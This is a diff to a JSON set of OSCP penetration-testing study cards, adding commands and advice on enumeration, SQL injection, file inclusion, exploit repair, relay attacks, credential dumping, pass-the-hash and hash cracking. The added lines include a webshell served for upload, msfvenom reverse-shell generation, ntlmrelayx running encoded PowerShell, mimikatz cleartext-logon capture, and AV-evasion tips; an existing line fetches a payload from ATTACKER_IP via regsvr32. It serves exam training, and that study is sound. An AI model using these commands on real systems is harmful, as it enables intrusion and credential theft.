@@ -731,7 +731,7 @@
    }
   ],
   "expected": "A single ttl= value, plus whatever step 3 already told you: 445/3389/5985 and an SMB OS string point to Windows, 22 with an OpenSSH banner points to Linux.",
-  "interpretation": "Prefer the evidence you already hold. The SMB and HTTP banners from step 3 identify the OS far more reliably than TTL, which any hop or host can change. Reach for -O only when the service evidence is genuinely ambiguous — its fingerprint matching is a guess with a confidence score, and it needs root. Record the answer on the workspace so the right privilege-escalation guides surface.",
+  "interpretation": "Prefer the evidence you already hold. The SMB and HTTP banners from step 3 identify the OS far more reliably than TTL, which any hop or host can change. Reach for -O only when the service evidence is genuinely ambiguous — its fingerprint matching is a guess with a confidence score, and it needs root. Record the answer on the workspace so the right privilege-escalation guides surface.\n\nOn Linux the codename gives you the release, and the release is what decides a kernel exploit: Jammy is 22.04, Focal 20.04, Bionic 18.04. cat /etc/os-release is worth a line in your notes for every Linux host, because matching the exploit to the exact build is the difference between a root shell and a crashed machine you then have to revert.",
   "decision": [
    {
     "set": "done_find",
@@ -1660,6 +1660,18 @@
   ],
   "alternatives": [
    {
+    "cmd": "host '<DOMAIN>'; host www.'<DOMAIN>'; nslookup -type=TXT info.'<DOMAIN>' $IP",
+    "explanation": "Forward lookups and a TXT record straight off the server. TXT is where SPF, verification strings and the occasional credential sit"
+   },
+   {
+    "cmd": "for h in $(cat /usr/share/seclists/Discovery/DNS/subdomains-top1million-5000.txt); do host $h.'<DOMAIN>'; done | grep -v 'not found'",
+    "explanation": "Subdomain brute force with nothing but host, when dnsrecon is refused or you want to control the list"
+   },
+   {
+    "cmd": "dnsrecon -d '<DOMAIN>' -D /usr/share/seclists/Discovery/DNS/subdomains-top1million-5000.txt -t brt",
+    "explanation": "The same brute force done properly - faster, and it reports the record type as well as the name"
+   },
+   {
     "cmd": "host -t mx '<DOMAIN>'; host -t txt '<DOMAIN>'; host -t ns '<DOMAIN>'",
     "explanation": "Record types one at a time - mail, text and nameserver records name hosts the zone transfer may not"
    },
@@ -1940,6 +1952,14 @@
    }
   ],
   "alternatives": [
+   {
+    "cmd": "sudo nmap -p <PORT> --script=http-enum $IP",
+    "explanation": "NSE walks a list of known paths and apps before you start a directory brute - cheap, and allowed where a scanner is not"
+   },
+   {
+    "cmd": "gobuster dir -u http://$IP:<PORT> -w /usr/share/wordlists/dirb/big.txt -p pattern.txt",
+    "explanation": "Pattern mode for versioned APIs: a pattern file of {GOBUSTER}/v1 and /v2 finds endpoints a flat list never will"
+   },
    {
     "cmd": "nikto -h https://$IP:<PORT> -ssl -maxtime 300 -nointeractive",
     "explanation": "WHEN the standard scan reports a protocol error or an empty page: this forces TLS. Nikto guesses from the port number and gets 8443 wrong often enough to matter"
@@ -2541,6 +2561,14 @@
    }
   ],
   "alternatives": [
+   {
+    "cmd": "nmap -v -p 139,445 --script smb-os-discovery $IP -oG scans/smb.txt",
+    "explanation": "OS, domain and NetBIOS name before authentication. Needs SMBv1, which modern Windows disables - an empty result is the protocol, not the host"
+   },
+   {
+    "cmd": "net view \\\\\\\\<HOST> /all",
+    "explanation": "Share list from a Windows host using nothing but the built-in client - works when smbclient has no route"
+   },
    {
     "cmd": "sudo nbtscan -r $SUBNET",
     "explanation": "NetBIOS sweep across the subnet - names and logged-on users, and it finds hosts that ignore ping"
@@ -6112,7 +6140,7 @@
    }
   ],
   "expected": "A successful bypass logs you in or returns the post-login page instead of the error. A wrong column count produces a database error naming the engine, for example 'The used SELECT statements have a different number of columns', which is itself useful. A working UNION renders your injected values in place of real records, so a column that shows '2' on screen is the column you can read data through.",
-  "interpretation": "The finding is a difference, not an error message. A 500 page proves only that you broke something, and plenty of applications return an identical 500 for a bad quote and for a bad integer; what proves injection is that a true condition and a false condition render differently while the request is otherwise identical. Read errors for the engine name before you read them for the vulnerability, because the whole rest of the attack path depends on whether this is MySQL, MSSQL or PostgreSQL. Two things waste real exam time here. The first is grinding payload variations at a parameter that is not injectable, when the correct move after roughly a dozen clean tests is to go back to content discovery and find another input. The second is a WAF or filter that strips quotes and returns the same page for everything, which looks exactly like a non-injectable parameter - if the response is byte-identical for both a syntactically valid and a syntactically broken payload, you are being filtered, not told the truth. Note that '-- -' is a comment with a trailing space-dash for MySQL's benefit; the hyphen matters, so copy these payloads rather than shortening them, and URL-encode them when they go in a query string.",
+  "interpretation": "The finding is a difference, not an error message. A 500 page proves only that you broke something, and plenty of applications return an identical 500 for a bad quote and for a bad integer; what proves injection is that a true condition and a false condition render differently while the request is otherwise identical. Read errors for the engine name before you read them for the vulnerability, because the whole rest of the attack path depends on whether this is MySQL, MSSQL or PostgreSQL. Two things waste real exam time here. The first is grinding payload variations at a parameter that is not injectable, when the correct move after roughly a dozen clean tests is to go back to content discovery and find another input. The second is a WAF or filter that strips quotes and returns the same page for everything, which looks exactly like a non-injectable parameter - if the response is byte-identical for both a syntactically valid and a syntactically broken payload, you are being filtered, not told the truth. Note that '-- -' is a comment with a trailing space-dash for MySQL's benefit; the hyphen matters, so copy these payloads rather than shortening them, and URL-encode them when they go in a query string.\n\nTime-based blind is a reading technique, not a route to a shell: at a few seconds a character it will not get you a password before the exam ends. Spend the effort finding a UNION path instead, and use the time-based proof only to confirm the injection exists.",
   "decision": [
    {
     "set": "done_find",
@@ -6133,6 +6161,10 @@
    }
   ],
   "alternatives": [
+   {
+    "cmd": "' AND IF(1=1,sleep(3),'a') -- //",
+    "explanation": "The time-based confirmation. A three-second delay against an instant response is the injection proving itself when nothing is reflected"
+   },
    {
     "cmd": "' UNION SELECT null,table_name,null FROM information_schema.tables-- -",
     "explanation": "Enumerate database tables via UNION",
@@ -6252,7 +6284,7 @@
    }
   ],
   "expected": "A successful read dumps the file straight into the response body - root:x:0:0:root:/root:/bin/bash and the rest of /etc/passwd. The php:// filter returns a long base64 blob you decode to get PHP source. A poisoned-log hit returns the log lines with the output of your command in the middle of them, so you see 'www-data' or similar embedded in access-log text.",
-  "interpretation": "Confirm with /etc/passwd and nothing else, because it is the one file that is both always present and always readable. Count the ../ sequences rather than guessing: too few and you are still inside the web root, too many is harmless on Linux since / has no parent, so climb until it works. Distinguish three failure shapes. A blank page or a 200 with no content usually means the include failed silently with errors suppressed. An error naming the full path you tried is a gift - it tells you the web root and that your input reaches the filesystem. A page that renders normally and ignores your value entirely means the parameter is not a file path at all, and that is the point to stop. If a path is prefixed, php://filter still works where ../ does not, and if an extension is appended you will see it in the error. The log-poisoning step has one specific trap that wastes a lot of time: on Debian and Ubuntu, /var/log/apache2/access.log is owned root:adm and mode 0640, so the web user often cannot read it even when the LFI is perfect. A failed log include is therefore not evidence that log poisoning is impossible - try the alternative wrappers and the session, mail and /proc/self/fd routes on their own cards before giving up.",
+  "interpretation": "Confirm with /etc/passwd and nothing else, because it is the one file that is both always present and always readable. Count the ../ sequences rather than guessing: too few and you are still inside the web root, too many is harmless on Linux since / has no parent, so climb until it works. Distinguish three failure shapes. A blank page or a 200 with no content usually means the include failed silently with errors suppressed. An error naming the full path you tried is a gift - it tells you the web root and that your input reaches the filesystem. A page that renders normally and ignores your value entirely means the parameter is not a file path at all, and that is the point to stop. If a path is prefixed, php://filter still works where ../ does not, and if an extension is appended you will see it in the error. The log-poisoning step has one specific trap that wastes a lot of time: on Debian and Ubuntu, /var/log/apache2/access.log is owned root:adm and mode 0640, so the web user often cannot read it even when the LFI is perfect. A failed log include is therefore not evidence that log poisoning is impossible - try the alternative wrappers and the session, mail and /proc/self/fd routes on their own cards before giving up.\n\nGet the poisoning payload right the first time. A malformed PHP one-liner written into the log breaks every later include of that file - the parse error happens before your code runs, and the only way back is a revert. Test the syntax locally first. The XAMPP log lives at C:\\xampp\\apache\\logs\\access.log rather than under /var/log.",
   "decision": [
    {
     "set": "done_find",
@@ -6611,6 +6643,10 @@
    }
   ],
   "alternatives": [
+   {
+    "cmd": "cp /usr/share/webshells/php/simple-backdoor.php . && python3 -m http.server 80",
+    "explanation": "The shipped webshell plus a server to fetch it from - the course RFI and upload payload, already on Kali"
+   },
    {
     "cmd": "cp shell.php shell.pHp",
     "explanation": "Case variation bypass",
@@ -8394,6 +8430,14 @@
   "expected": "A read returns the file inline: /etc/passwd as root:x:0:0 lines with the service and real accounts at the bottom, config.php as PHP source containing a database username and password, crontab as lines with five time fields plus a user and a command. A failed read returns a 404, the application's own error, or nothing.",
   "interpretation": "Treat /etc/passwd as the map rather than the prize: the accounts with real shells and home directories at the bottom of the file are the ones whose keys, history and dotfiles are worth requesting next. Path guessing is where the time goes, so cut it down - the web root from a server error, a phpinfo page or the Apache configuration tells you where the application lives, which turns a dozen config.php guesses into one request. Read a failure for what it is: an empty response can mean the file does not exist, that it exists and the web user cannot read it, or that your traversal depth is wrong, and only the error text or a successful read of a neighbouring file distinguishes them. Specifically, /etc/shadow failing is expected because it is root-only, and that failure says nothing about your access. If you do get a config file with database credentials, do not stop at the database - try that password against SSH and against every user you saw in /etc/passwd, because credential reuse is the intended route on a large share of these machines.",
   "alternatives": [
+   {
+    "cmd": "curl -s 'http://$IP/index.php?page=../../../../../../Windows/System32/drivers/etc/hosts'",
+    "explanation": "The Windows equivalent of /etc/passwd - it always exists and proves the traversal"
+   },
+   {
+    "cmd": "curl -s 'http://$IP/index.php?page=..\\..\\..\\..\\inetpub\\wwwroot\\web.config'",
+    "explanation": "IIS keeps connection strings in web.config. Try both slash directions: the filter often blocks only one"
+   },
    {
     "cmd": "curl http://$IP/page.php?file=../../../home/<USER>/.ssh/id_rsa",
     "explanation": "SSH private key — instant shell if found (try each user from /etc/passwd)",
@@ -12035,6 +12079,10 @@
   ],
   "alternatives": [
    {
+    "cmd": "grep -l Exploits /usr/share/nmap/scripts/*.nse",
+    "explanation": "Which NSE scripts actually exploit rather than detect - searchsploit is not the only local database you have"
+   },
+   {
     "cmd": "searchsploit --exclude='dos' '<service>'",
     "explanation": "Drops denial-of-service entries, which are most of the noise on a popular service"
    },
@@ -12344,7 +12392,7 @@
    }
   ],
   "expected": "gcc exits silently and leaves an executable, or prints errors naming the missing header or library. A Python exploit normally prints usage text when called with the wrong arguments, which is the cheapest way to learn what it actually expects.",
-  "interpretation": "Most published exploits fail for configuration reasons, not because the target is patched, so separate the two before you give up. The recurring causes, in rough order of frequency: a callback address still set to the author's own IP, a Python 2 script run under Python 3 (print statements and str-versus-bytes on sockets), a target path or endpoint that differs on this install, and a version check inside the script that refuses a banner it would actually work against. Compile errors about missing headers are a Kali problem you can fix; a binary that builds here and segfaults on the target is usually a glibc or architecture mismatch, and -static or compiling on a matching system is the answer. Read the whole file before running it: published PoCs include ones that are destructive, ones that are deliberately sabotaged, and ones that phone home. If an exploit compiles, runs cleanly, and the service does not fall over, that is a real result - the target is probably not vulnerable, and running three more copies of the same CVE is the classic way to lose an hour. The exam machines are built around slightly outdated software, so one carefully fixed exploit beats five fired blind.",
+  "interpretation": "Most published exploits fail for configuration reasons, not because the target is patched, so separate the two before you give up. The recurring causes, in rough order of frequency: a callback address still set to the author's own IP, a Python 2 script run under Python 3 (print statements and str-versus-bytes on sockets), a target path or endpoint that differs on this install, and a version check inside the script that refuses a banner it would actually work against. Compile errors about missing headers are a Kali problem you can fix; a binary that builds here and segfaults on the target is usually a glibc or architecture mismatch, and -static or compiling on a matching system is the answer. Read the whole file before running it: published PoCs include ones that are destructive, ones that are deliberately sabotaged, and ones that phone home. If an exploit compiles, runs cleanly, and the service does not fall over, that is a real result - the target is probably not vulnerable, and running three more copies of the same CVE is the classic way to lose an hour. The exam machines are built around slightly outdated software, so one carefully fixed exploit beats five fired blind.\n\nTwo things break a public exploit more often than the vulnerability being absent. HTTPS verification: add verify=False to the requests call, or the script dies before it reaches the target. And an \"index out of range\" is almost never the exploit failing - it is the parsing not matching the response, so print the response and fix the regex or the split rather than hunting for another PoC.\n\nWhen a memory-corruption exploit needs fixing, the return address is the part that is actually specific to your target: it has to exist in a module loaded on that host and that OS build, so an address lifted from the PoC author’s machine is the usual reason a correct exploit does nothing. Check the bad character list too, then the offsets, then the shellcode.",
   "decision": [
    {
     "set": "done_find",
@@ -12364,6 +12412,14 @@
    }
   ],
   "alternatives": [
+   {
+    "cmd": "msfvenom -p windows/shell_reverse_tcp LHOST=<KALI_IP> LPORT=443 EXITFUNC=thread -f c -b \"\\x00\\x0a\\x0d\"",
+    "explanation": "EXITFUNC=thread keeps the exploited service alive instead of killing it as your shell exits - the difference between one shot and several"
+   },
+   {
+    "cmd": "sudo wine ./exploit.exe",
+    "explanation": "Run a cross-compiled Windows exploit on Kali first. Crashing your own wine is cheaper than burning a revert"
+   },
    {
     "cmd": "python3 exploit.py $IP '<PORT>'",
     "explanation": "Run a Python exploit against the target",
@@ -12436,7 +12492,7 @@
    }
   ],
   "expected": "The generator prints one long base64 string. The HTA command writes evil.hta into your current directory. swaks prints the whole SMTP transcript and ends in a 250 acceptance or an explicit rejection code. Your listener shows the callback only if the simulated user actually opens the attachment.",
-  "interpretation": "Encoding is where this quietly fails. powershell -e wants base64 of UTF-16LE; base64 of plain ASCII decodes to garbage and PowerShell exits without saying anything useful, so verify your blob decodes back to the command before you build the HTA. The HTA itself runs through mshta in the user's own context, never as SYSTEM, so a successful callback is a foothold and not an escalation. On any current Windows build, HTA with an ActiveXObject shell call is well-signatured, and the failure mode is total silence - no error reaches you, which is exactly what \"no user is simulated\" also looks like. That ambiguity is the real risk here: an SMTP 250 proves the mail was accepted, nothing more. Confirm the delivery service is real and that --server points at whatever actually relays mail, check the attachment path exists, then give it one payload variation and a few minutes. If nothing comes back, treat client-side as not the route and go back to the services, rather than iterating payloads for an hour. A plain SMB listener is the other half of this card and answers a different question - whether the host reaches out to you at all. Use impacket-smbserver, not Responder with poisoning: spoofing is prohibited and costs that machine its points.",
+  "interpretation": "Encoding is where this quietly fails. powershell -e wants base64 of UTF-16LE; base64 of plain ASCII decodes to garbage and PowerShell exits without saying anything useful, so verify your blob decodes back to the command before you build the HTA. The HTA itself runs through mshta in the user's own context, never as SYSTEM, so a successful callback is a foothold and not an escalation. On any current Windows build, HTA with an ActiveXObject shell call is well-signatured, and the failure mode is total silence - no error reaches you, which is exactly what \"no user is simulated\" also looks like. That ambiguity is the real risk here: an SMTP 250 proves the mail was accepted, nothing more. Confirm the delivery service is real and that --server points at whatever actually relays mail, check the attachment path exists, then give it one payload variation and a few minutes. If nothing comes back, treat client-side as not the route and go back to the services, rather than iterating payloads for an hour. A plain SMB listener is the other half of this card and answers a different question - whether the host reaches out to you at all. Use impacket-smbserver, not Responder with poisoning: spoofing is prohibited and costs that machine its points.\n\nTwo mechanics decide whether a macro ever runs. Save as .doc or .docm - .docx cannot store macros at all - and put the code in AutoOpen and Document_Open so it fires on open. Mark-of-the-Web means the user still has to click Enable Content, which is why this is a low-probability exam path: the exam has no simulated users. DDE and OLE are unreliable on current builds.",
   "decision": [
    {
     "set": "done_find",
@@ -16089,6 +16145,14 @@
   ],
   "alternatives": [
    {
+    "cmd": "powershell -c \"Test-NetConnection -Port <PORT> <HOST>\"",
+    "explanation": "Port check from a Windows foothold with nothing uploaded - the course method when you cannot run nmap there"
+   },
+   {
+    "cmd": "powershell -c \"1..1024 | % {echo ((New-Object Net.Sockets.TcpClient).Connect('<HOST>',$_)) 'open ' + $_} 2>$null\"",
+    "explanation": "A range scan in pure .NET. Slow, but it needs no binary and no outbound connection of its own"
+   },
+   {
     "cmd": "netsh interface portproxy add v4tov4 listenport=8888 listenaddress=0.0.0.0 connectport=8888 connectaddress=127.0.0.1",
     "explanation": "Windows built-in portproxy - forward the port with no extra tooling",
     "note": "Opens the port externally on the target (listenaddress 0.0.0.0), which is noisier than a reverse tunnel; remove it afterwards."
@@ -16825,6 +16889,14 @@
    }
   ],
   "alternatives": [
+   {
+    "cmd": "powershell -c \"Get-ComputerInfo | select DeviceGuard*\"",
+    "explanation": "Credential Guard check before you plan around LSASS: with it on, domain hashes live in LsaIso and mimikatz will not see them"
+   },
+   {
+    "cmd": "privilege::debug token::elevate misc::memssp",
+    "explanation": "When Credential Guard blocks the dump: log the NEXT logon in cleartext to C:\\Windows\\System32\\mimilsa.log. Local hashes are still dumpable either way"
+   },
    {
     "cmd": "impacket-dpapi masterkey -file masterkey_file -sid S-1-5-21-... -password 'userpassword'",
     "explanation": "Offline: decrypt a DPAPI master key file with the user password, no LSASS access needed",
@@ -20115,7 +20187,7 @@
    }
   ],
   "expected": "nxc prints a plus marker with the domain and account for a hash that authenticates, and appends (Pwn3d!) where that account is a local admin. A rejected hash gives STATUS_LOGON_FAILURE immediately.",
-  "interpretation": "Only the NT half is usable. Where a tool wants the full LM:NT pair, the LM field is padding, so the empty value before the colon is correct rather than a typo. This is NTLM authentication, so it fails wherever NTLM is disabled or only Kerberos is accepted, and the symptom is an immediate rejection of a hash you know is good. The most common mix-up on this card is hash type: a 32-hex NT hash can be passed, while anything shaped like user::DOMAIN:challenge:response captured from Responder is an NTLMv2 response and can only be cracked or relayed - it will never pass. Set the hash as the active credential in Loot rather than pasting it into the command: the substitution engine converts -p to -H for nxc and to -hashes :NT for impacket, which is what the LM:NT padding question is really about. Account scope is the second trap: a local account's hash must be used with local authentication, and passing it with -d domain.local fails as though the hash were wrong. Access level differs by tool, so choose deliberately: psexec needs local admin because it writes to ADMIN$ and creates a service, and gives you SYSTEM; evil-winrm gives the user's own context and will work for a non-admin in the right group. If nxc validates the hash but psexec fails, suspect AV on the dropped service binary rather than authentication, and try another execution method on the lateral-movement card.",
+  "interpretation": "Only the NT half is usable. Where a tool wants the full LM:NT pair, the LM field is padding, so the empty value before the colon is correct rather than a typo. This is NTLM authentication, so it fails wherever NTLM is disabled or only Kerberos is accepted, and the symptom is an immediate rejection of a hash you know is good. The most common mix-up on this card is hash type: a 32-hex NT hash can be passed, while anything shaped like user::DOMAIN:challenge:response captured from Responder is an NTLMv2 response and can only be cracked or relayed - it will never pass. Set the hash as the active credential in Loot rather than pasting it into the command: the substitution engine converts -p to -H for nxc and to -hashes :NT for impacket, which is what the LM:NT padding question is really about. Account scope is the second trap: a local account's hash must be used with local authentication, and passing it with -d domain.local fails as though the hash were wrong. Access level differs by tool, so choose deliberately: psexec needs local admin because it writes to ADMIN$ and creates a service, and gives you SYSTEM; evil-winrm gives the user's own context and will work for a non-admin in the right group. If nxc validates the hash but psexec fails, suspect AV on the dropped service binary rather than authentication, and try another execution method on the lateral-movement card.\n\nTwo limits worth knowing before you spend time here. Pass-the-hash is NTLM only - a Kerberos-only path will refuse it, which is one reason an attack that works by hostname fails by IP. And a local account that is not RID 500 is filtered by UAC remote restrictions, so a correct hash for a local admin that is not THE Administrator can still be denied over the network. That is a configuration answer, not a wrong hash.",
   "decision": [
    {
     "set": "done_find",
@@ -20135,6 +20207,14 @@
    }
   ],
   "alternatives": [
+   {
+    "cmd": "smbclient \\\\\\\\\\\\\\\\$IP\\\\\\\\<SHARE> -U Administrator --pw-nt-hash '<NTHASH>'",
+    "explanation": "smbclient takes the hash directly - no cracking, no impacket, when all you want is the share"
+   },
+   {
+    "cmd": "impacket-psexec -hashes 00000000000000000000000000000000:'<NTHASH>' Administrator@$IP",
+    "explanation": "The course form, with the LM half written out as zeros. A bare colon works too; both mean an empty LM half"
+   },
    {
     "cmd": "evil-winrm -i $IP -u user -H '<NTLM_HASH>'",
     "explanation": "WinRM shell with the hash, in the user's own context rather than SYSTEM",
@@ -20241,6 +20321,10 @@
    }
   ],
   "alternatives": [
+   {
+    "cmd": "sudo impacket-ntlmrelayx --no-http-server -smb2support -t <TARGET> -c \"powershell -enc <B64>\"",
+    "explanation": "The course form. --no-http-server frees port 80 and avoids fighting your own listener for the authentication"
+   },
    {
     "cmd": "sudo responder -I tun0 -A",
     "explanation": "Analyze mode only - passive, poisons nothing, shows you what is already broadcasting. Safe on the exam"
@@ -24824,7 +24908,7 @@
    }
   ],
   "expected": "hashid2 prints the identified type, the hashcat mode and a suggested command; with -c it either prints the recovered plaintext or states that it was not cracked. hashcat --identify prints a list of candidate modes. The shape itself is the result: $6$... is sha512crypt, 32 hex is NTLM or MD5, user::DOMAIN:<challenge>:<blob> is NetNTLMv2, $krb5tgs$ / $krb5asrep$ are Kerberos.",
-  "interpretation": "The decision this card exists for is not \"which mode\" but \"crack, pass, or leave it\". An NT hash can be used directly with pass-the-hash, so cracking it is optional and often a waste of exam time. A machine account hash (account name ending in $) is a random machine-generated password and will not crack — treat identifying one as a completed check with a negative cracking answer. Domain cached credentials (DCC2/mscash2) are deliberately slow and at any realistic scale will not finish inside the exam, so note them and move on. bcrypt is the same story in a web context. The ambiguity that actually bites is 32 hex characters: MD5 and NTLM are indistinguishable by shape, so let the source decide — SAM or secretsdump means NTLM, a web application table means MD5. The other recurring self-inflicted failure is documented in this task's own note: hashid2 prints formatted, coloured text, so redirecting it into a hash file produces a file hashcat rejects with \"Token length exception\". Use -c when you want it to write the hash file itself.",
+  "interpretation": "The decision this card exists for is not \"which mode\" but \"crack, pass, or leave it\". An NT hash can be used directly with pass-the-hash, so cracking it is optional and often a waste of exam time. A machine account hash (account name ending in $) is a random machine-generated password and will not crack — treat identifying one as a completed check with a negative cracking answer. Domain cached credentials (DCC2/mscash2) are deliberately slow and at any realistic scale will not finish inside the exam, so note them and move on. bcrypt is the same story in a web context. The ambiguity that actually bites is 32 hex characters: MD5 and NTLM are indistinguishable by shape, so let the source decide — SAM or secretsdump means NTLM, a web application table means MD5. The other recurring self-inflicted failure is documented in this task's own note: hashid2 prints formatted, coloured text, so redirecting it into a hash file produces a file hashcat rejects with \"Token length exception\". Use -c when you want it to write the hash file itself.\n\nWork out the cost before you start. Keyspace is charset to the power of length; divide by the rate hashcat -b reports on your own hardware and you have the time estimate. A crack that will take a week is a decision, not a background task - note the hash and move on. For formats hashcat does not handle, John takes custom rules in /etc/john/john.conf under a [List.Rules:name] header, used with --rules=name.\n\nOne thing to check before the exam rather than during it: the rule every guide names, best64, is not in hashcat’s rules directory on this build - hashcat ships best66, and best64 sits under /usr/share/john/rules. Either works, but a command that names a file that is not there fails in a way that reads like the hash being wrong.",
   "decision": [
    {
     "set": "done_find",
@@ -24844,6 +24928,22 @@
    }
   ],
   "alternatives": [
+   {
+    "cmd": "sudo gunzip -k /usr/share/wordlists/rockyou.txt.gz",
+    "explanation": "rockyou ships compressed. Do this before the exam, not during it"
+   },
+   {
+    "cmd": "hashcat -b -m 1000",
+    "explanation": "Benchmark the mode on your own hardware: keyspace divided by this rate is how long the crack will take, which decides whether to start it at all"
+   },
+   {
+    "cmd": "echo '$1 c $!' > demo.rule && hashcat -r demo.rule --stdout wordlist.txt | head",
+    "explanation": "See what a rule actually produces before spending hours on it. Rules on one line apply together; on separate lines they are separate candidates"
+   },
+   {
+    "cmd": "ls /usr/share/hashcat/rules/ && hashcat -m <MODE> hashes.txt /usr/share/wordlists/rockyou.txt -r /usr/share/hashcat/rules/best66.rule --force",
+    "explanation": "best66 first - note this Kali ships best66, not the best64 every guide names, and best64 is under /usr/share/john/rules. Match the rule set to the password policy you found"
+   },
    {
     "cmd": "hash-identifier",
     "explanation": "Interactive identifier — paste the hash at the prompt",
@@ -25362,7 +25462,7 @@
   "objective": "Use a binary already present on the host to download or execute, so you never have to install a tool of your own.",
   "env": "windows",
   "expected": "certutil prints \"CertUtil: -URLCache command completed successfully\" and leaves the file at the path you specified. The execution-oriented ones usually print nothing, so your HTTP server log and your listener are the only evidence of whether the target fetched and ran the payload.",
-  "interpretation": "The value of these is availability, not stealth: they are signed Microsoft binaries that already exist on the host, so nothing has to be installed and path-based restrictions often permit them. Claims that a given one bypasses AppLocker come from specific default rule sets and older builds, so verify on the host in front of you rather than assuming. Structurally they split in two: certutil and msiexec move a file, while mshta, regsvr32, rundll32 and InstallUtil execute content you must be hosting — and for the second group your Kali web server log is the fastest way to tell whether the target ever reached you. The split matters for triage. If your server shows no request, the problem is egress or the URL. If it shows the request but nothing reaches your listener, the payload ran and was stopped, or it ran and crashed, and the answer is a different payload rather than a different LOLBAS.",
+  "interpretation": "The value of these is availability, not stealth: they are signed Microsoft binaries that already exist on the host, so nothing has to be installed and path-based restrictions often permit them. Claims that a given one bypasses AppLocker come from specific default rule sets and older builds, so verify on the host in front of you rather than assuming. Structurally they split in two: certutil and msiexec move a file, while mshta, regsvr32, rundll32 and InstallUtil execute content you must be hosting — and for the second group your Kali web server log is the fastest way to tell whether the target ever reached you. The split matters for triage. If your server shows no request, the problem is egress or the URL. If it shows the request but nothing reaches your listener, the payload ran and was stopped, or it ran and crashed, and the answer is a different payload rather than a different LOLBAS.\n\nTest any payload offline, against the product you actually saw on the box. Never upload it to VirusTotal: samples are shared with vendors, and a payload you submit can be signatured before you use it. On-disk packers and crypters are out of scope; the in-memory route - a PowerShell loader doing VirtualAlloc, a copy and CreateThread over msfvenom shellcode - is what the course teaches, and renaming the variables is often enough to beat the signature.",
   "alternatives": [
    {
     "cmd": "regsvr32 /s /n /u /i:http://ATTACKER_IP/payload.sct scrobj.dll",
@@ -26137,8 +26237,16 @@
   "kind": "reference",
   "objective": "Drive Metasploit on the one machine you have chosen to spend your allowance on, with no ambiguity about which machine that was.",
   "env": "kali",
-  "interpretation": "Before any of this, be sure of two things: that this is the machine you have decided to spend the allowance on, and that you have written down which machine and when. The official restriction is that Metasploit and the Meterpreter payload may be used against only ONE target machine of your choosing, and that automated exploitation frameworks are otherwise not permitted on exam targets. Confirm the current wording in the official OSCP exam guide and treat it, not this card, as authoritative. This card's position is that catching an msfvenom payload with exploit/multi/handler spends the allowance while catching a stageless payload with nc does not. That is the conservative reading and it is the one to work with, because assuming it counts costs you only convenience. Selecting a Meterpreter payload is not ambiguous under any reading: that is the restricted use, on that machine. Practically: msfconsole has no command chaining, so the multi-line entries here are one command per line, and run the handler as a background job so you keep the console. Keep the machine you used it on consistent between your notes and your report.",
+  "interpretation": "Before any of this, be sure of two things: that this is the machine you have decided to spend the allowance on, and that you have written down which machine and when. The official restriction is that Metasploit and the Meterpreter payload may be used against only ONE target machine of your choosing, and that automated exploitation frameworks are otherwise not permitted on exam targets. Confirm the current wording in the official OSCP exam guide and treat it, not this card, as authoritative. This card's position is that catching an msfvenom payload with exploit/multi/handler spends the allowance while catching a stageless payload with nc does not. That is the conservative reading and it is the one to work with, because assuming it counts costs you only convenience. Selecting a Meterpreter payload is not ambiguous under any reading: that is the restricted use, on that machine. Practically: msfconsole has no command chaining, so the multi-line entries here are one command per line, and run the handler as a background job so you keep the console. Keep the machine you used it on consistent between your notes and your report.\n\nThe database is worth the thirty seconds even under the one-machine rule, because db_nmap, hosts, services -p 445 --rhosts and creds give you a searchable record of the whole exam rather than scrollback. Note what the restriction actually covers: modules and Meterpreter are the one machine, while multi/handler and msfvenom are allowed everywhere - though a Meterpreter payload caught by multi/handler still spends your one machine.",
   "alternatives": [
+   {
+    "cmd": "sudo msfdb init && sudo msfconsole -q -x \"db_status; workspace -a exam\"",
+    "explanation": "Database first: without it hosts, services and creds do not persist, and the workspace keeps one exam separate from your practice"
+   },
+   {
+    "cmd": "msfconsole -q -x \"use multi/handler; set payload windows/x64/shell_reverse_tcp; set LHOST <KALI_IP>; set LPORT 443; set ExitOnSession false; run -j\"",
+    "explanation": "ExitOnSession false plus run -j keeps the handler alive for a second shell. multi/handler is allowed on every target"
+   },
    {
     "cmd": "search '<service_name>'",
     "explanation": "Search for a module by service name or CVE. <service_name> is a placeholder"
